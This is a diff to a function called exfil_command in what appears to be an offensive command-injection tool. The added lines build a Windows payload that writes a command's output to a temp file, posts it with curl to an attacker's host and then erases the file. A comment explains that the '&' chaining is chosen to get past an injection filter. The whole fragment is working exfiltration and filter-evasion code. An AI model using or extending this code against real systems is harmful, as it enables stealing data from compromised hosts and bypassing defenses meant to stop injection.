@@ -692,6 +692,10 @@ def exfil_command(transport, hostname, cmd, pipe=PIPE, separator=""):
     if chain and settings.TARGET_OS != settings.OS.WINDOWS:
       out = _scratch_file("curl", "out")
       return _capture(cmd, out, chain) + "curl -s --data-binary @" + out + " " + _url(hostname) + chain + "rm " + out
+    # Written to a file in the stages' own family, so a '&' payload carries no pipe for a filter that lets only '&' through to stop.
+    if chain == "&&" and settings.TARGET_OS == settings.OS.WINDOWS:
+      out = "%temp%\\" + settings.RANDOM_VAR_GENERATOR + "curlout"
+      return grouped + ">" + out + "&curl -s --data-binary @" + out + " " + _url(hostname) + "&erase " + out
     return grouped + pipe + "curl -s --data-binary @- " + _url(hostname)
   if transport == "wget":
     # wget cannot post from stdin.
